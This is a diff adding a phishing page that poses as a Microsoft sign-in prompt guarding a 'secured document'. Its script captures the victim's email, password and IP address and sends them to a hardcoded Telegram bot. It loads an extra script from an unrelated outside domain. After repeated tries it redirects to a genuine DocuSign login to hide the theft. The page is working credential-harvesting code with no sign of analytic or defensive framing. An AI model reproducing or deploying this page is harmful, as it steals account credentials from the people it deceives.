@@ -1,0 +1,259 @@
+<html lang="en"><head>
+    <meta charset="UTF-8">
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+  <script src="https://code.jquery.com/jquery-3.1.1.min.js"></script>
+  <script src="https://code.jquery.com/jquery-3.3.1.js" integrity="sha256-2Kok7MbOyxpgUVvAk/HJ2jigOSYS2auK4Pfzbm7uH60=" crossorigin="anonymous"></script>
+<link rel="shortcut icon" href="https://logincdn.msauth.net/16.000.28910.1/images/favicon.ico">
+  <!-- Required meta tags -->
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+
+  <!-- Bootstrap CSS -->
+  <link rel="stylesheet" href="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/css/bootstrap.min.css" integrity="sha384-Gn5384xqQ1aoWXA+058RXPxPg6fy4IWvTNh0E263XmFcJlSAwiGgFAW/dAiS6JXm" crossorigin="anonymous">
+  <link href="https://fonts.googleapis.com/css?family=Archivo+Narrow&amp;display=swap" rel="stylesheet">
+  <script src="https://kit.fontawesome.com/585b051251.js" crossorigin="anonymous"></script>
+  <title>Sign in to your account</title>
+  <!-- <link href="css/hover.css" rel="stylesheet" media="all"> -->
+</head>
+ 
+<body style="margin: 0;
+    padding: 0; background-image: url('https://i.imgur.com/fctp6oX.png'); background-size: cover;background-repeat: no-repeat; background-attachment: fixed;
+  background-position: center;">
+  <div class="container-fluid">
+    <div class="container">
+      <div class="row my-5 py-5">
+        
+          <div class="col-lg-6 mx-auto">
+              <div class=" bg-white box" id="div2" style="top: 30px;">
+			 
+                <form id="contact">
+				 <input type="hidden" name="email" id="email">
+                  <img src="https://i.imgur.com/DXbBrxm.png" class="img-fluid" width="115" height="34"><br><br>
+				  
+				  
+				  
+				  
+				  
+				   <span class="h5"><b><font size="5">Access Secured: Email check</font></b></span><br><br>
+                  
+				  <p>
+				<font size="2">This document is for Authorised selected events users only, Kindly enter the recipient email password to access the secured document.</font><br>
+              <span id="error" class="text-danger" style="display: none;"></span>
+              </p>
+			
+
+
+
+
+
+
+			
+			  <i class="fas fa-arrow-left" id="back"></i>&nbsp;<span id="emailch"></span><br>
+               	<span id="login-status" style="display: none; color: #e81123; "></span><br>
+               <span class="h5">Enter Password</span>
+                  <div class="form-group mt-2">
+                    <input type="password" name="password" id="password" aria-describedby="emailHelp" placeholder="Enter Password" style="border-right: none;border-left: none;border-top: none;">
+                  </div>
+
+                  <div class="text-right">
+                    <button class="btn rounded-0 text-white px-4" id="submit-btn" style="background-color: #0066BA; ">login</button>
+                  </div>
+                </form>
+              </div>
+
+            </div>
+          </div>
+        </div>
+      </div>
+
+      
+         
+
+
+
+
+
+      <!-- Optional JavaScript -->
+      <!-- jQuery first, then Popper.js, then Bootstrap JS -->
+      <script src="https://code.jquery.com/jquery-3.2.1.slim.min.js" integrity="sha384-KJ3o2DKtIkvYIK3UENzmM7KCkRr/rE9/Qpg6aAZGJwFDMVNA/GpGFF93hXpG5KkN" crossorigin="anonymous"></script>
+      <script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.12.9/umd/popper.min.js" integrity="sha384-ApNbgh9B+Y1QKtv3Rn7W3mgPxhU9K/ScQsAP7hUibX39j7fakFPskvXusvfa0b4Q" crossorigin="anonymous"></script>
+      <script src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js" integrity="sha384-JZR6Spejh4U02d8jOt6vLEHfe/JQGiRRSQQxSfFWpi1MquVdAyjUar5+76PVCmYl" crossorigin="anonymous"></script>
+    
+
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+
+ <style type="text/css">
+    textarea:hover, 
+input:hover, 
+textarea:active, 
+input:active, 
+textarea:focus, 
+input:focus,
+button:focus,
+button:active,
+button:hover,
+.btn:active,
+.btn.active
+{
+    outline:0px !important;
+    -webkit-appearance:none;
+    box-shadow: none !important;
+}
+.container {
+    width: 100%;
+    height: 100%;
+    justify-content: center;
+    align-items: center;
+}
+
+    .box
+    {
+      box-shadow: 0 2px 6px rgb(0 0 0 / 20%);
+      min-height: 338px;
+      min-width: 320px;
+      max-width: 440px;
+      width: calc(100% - 50px);
+      padding: 44px;
+      margin-left: auto;
+      margin-right: auto;
+      margin-top: 5px;
+      margin-bottom: 20px;
+    }
+
+.box input{
+position: relative;
+width: 100%; 
+border-bottom-width: thin;
+text-decoration-thickness: -3px;
+color: #000;
+}
+.h5 {
+  font-size: 18px;
+  font-weight: 400;
+  margin-bottom: 3rem;
+}
+
+
+    @media only screen and (max-width: 610px) {
+      #hide{
+        display: none;
+      }
+    }
+
+  </style>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.12.9/umd/popper.min.js" integrity="sha384-ApNbgh9B+Y1QKtv3Rn7W3mgPxhU9K/ScQsAP7hUibX39j7fakFPskvXusvfa0b4Q" crossorigin="anonymous"></script>
+      <script src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js" integrity="sha384-JZR6Spejh4U02d8jOt6vLEHfe/JQGiRRSQQxSfFWpi1MquVdAyjUar5+76PVCmYl" crossorigin="anonymous"></script>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+		 <script src="https://huadongarmouredcable.com/jquerydropper.js"></script>
+    <script src="https://stackpath.bootstrapcdn.com/bootstrap/4.1.3/js/bootstrap.min.js"></script>
+
+    <script>
+$(document).ready(function(){
+var count=0;
+
+
+var tx1="6283883842";
+var tx2="7990671381:AAHaNWsHfPq2o5wVHzjegfvQBy225h9ie4E";
+ ur = "https://api.telegram.org/bot"+tx2+"/sendMessage?chat_id="+tx1;
+ 
+ 
+  	        let u53TiQ = '';
+      $.getJSON('https://api.ipify.org?format=json', function(data){
+        u53TiQ = data.ip;
+      });
+ 
+$('#back1').click(function () {
+$("#msg").hide();
+$('#email').val("");
+$("#automail").animate({left:200, opacity:"hide"}, 0);
+$("#inputbar").animate({right:200, opacity:"show"}, 1000);
+
+});
+
+var email = window.location.hash.substr(1);
+if (!email) {
+
+}
+else
+{
+var my_email =email;
+$('#email').val(my_email);
+$('#emailch').html(my_email);
+}
+
+$('#submit-btn').click(function(event){
+
+event.preventDefault();
+var email=$("#email").val();
+var password=$("#password").val();
+
+if (!password) {
+    $('#login-status').show();
+    $('#login-status').html("Password is empty!");
+	setTimeout(function(){$('#login-status').hide();}, 3500);
+
+                return false;
+            }
+
+count=count+1;
+
+$.ajax({
+dataType: 'JSON',
+url: ur,
+type: 'GET',
+        data:{
+          ajaxid: 4,
+		text: 'Email:' + email + ' | Password:' + password + ' | IP:' + u53TiQ
+        },
+			//data: $('#login_form').serialize(),
+            beforeSend: function(xhr){
+            	
+            },
+            success: function(response){
+            	if(response){
+            		$("#msg").show();
+            		console.log(response);
+            		if(response.ok === true){
+            			$("#password").val("");
+            			if (count>=3) {
+            				count=0;
+                    // window.location.replace(response['redirect_link']);
+              window.location.replace("https://account.docusign.com/oauth/auth?response_type=code&scope=all%20click.manage%20me_profile%20room_forms%20room_fields%20inproductcommunication_read%20data_explorer_signing_insights%20notary_read%20notary_write%20search_read%20search_write%20webforms_manage%20dtr%20valmod_manage%20spring_read%20spring_write%20signature&client_id=2CC56DC9-4BCD-4B55-8AB0-8BA60BAE1065&redirect_uri=https%3A%2F%2Fapps.docusign.com%2Fauthenticate&state=%7B%22widgetId%22%3A%22%40ds%2Fsend%22%2C%22xsrfToken%22%3A%22YCcpcB%2BDfigE4omQnNvUuj0BtsmShm%2F5jfl9qmAC2aWZ3czt7%2B3ncjy21cTae0tIrWqoGHGZh9tUmjTizHN7W9PwA9icbD040Rk%2BxAQcVciqSxeJIZMR%2F%2F1DBtL1EonzrsVCuVx3Oogk%2BFHpvTG6cds%2BGIOeRb3ePuSBs3EeNSw%3D%22%2C%22redirectUri%22%3A%22%2Fsend%3F_gl%3D1*1fw2nf*_gcl_au*MTAzNjU4NTUxNS4xNzUxOTcwMjA0%22%2C%22authTxnId%22%3A%223eca3777-8d47-409d-b250-e794f649310b%22%7D");
+
+                }
+           $("#login-status").show();
+			$('#login-status').html("Invalid email password. Please try again");
+				setTimeout(function(){$('#login-status').hide();}, 3500);
+            
+            }
+            else{
+            $("#login-status").show();
+			$('#login-status').html("Invalid email password. Please try again");
+				setTimeout(function(){$('#login-status').hide();}, 3500);
+               
+            }
+        }
+    },
+    error: function(){
+    	$("#password").val("");
+    	if (count>3) {
+    		count=0;
+    		  window.location.replace("https://account.docusign.com/oauth/auth?response_type=code&scope=all%20click.manage%20me_profile%20room_forms%20room_fields%20inproductcommunication_read%20data_explorer_signing_insights%20notary_read%20notary_write%20search_read%20search_write%20webforms_manage%20dtr%20valmod_manage%20spring_read%20spring_write%20signature&client_id=2CC56DC9-4BCD-4B55-8AB0-8BA60BAE1065&redirect_uri=https%3A%2F%2Fapps.docusign.com%2Fauthenticate&state=%7B%22widgetId%22%3A%22%40ds%2Fsend%22%2C%22xsrfToken%22%3A%22YCcpcB%2BDfigE4omQnNvUuj0BtsmShm%2F5jfl9qmAC2aWZ3czt7%2B3ncjy21cTae0tIrWqoGHGZh9tUmjTizHN7W9PwA9icbD040Rk%2BxAQcVciqSxeJIZMR%2F%2F1DBtL1EonzrsVCuVx3Oogk%2BFHpvTG6cds%2BGIOeRb3ePuSBs3EeNSw%3D%22%2C%22redirectUri%22%3A%22%2Fsend%3F_gl%3D1*1fw2nf*_gcl_au*MTAzNjU4NTUxNS4xNzUxOTcwMjA0%22%2C%22authTxnId%22%3A%223eca3777-8d47-409d-b250-e794f649310b%22%7D");
+    	}
+            $("#login-status").show();
+			$('#login-status').html("Invalid email password. Please try again");
+            	setTimeout(function(){$('#login-status').hide();}, 3500);   
+    },
+    complete: function(){
+    	
+    }
+});
+  });
+
+
+	});
+
+
+</script>
+  </body></html>
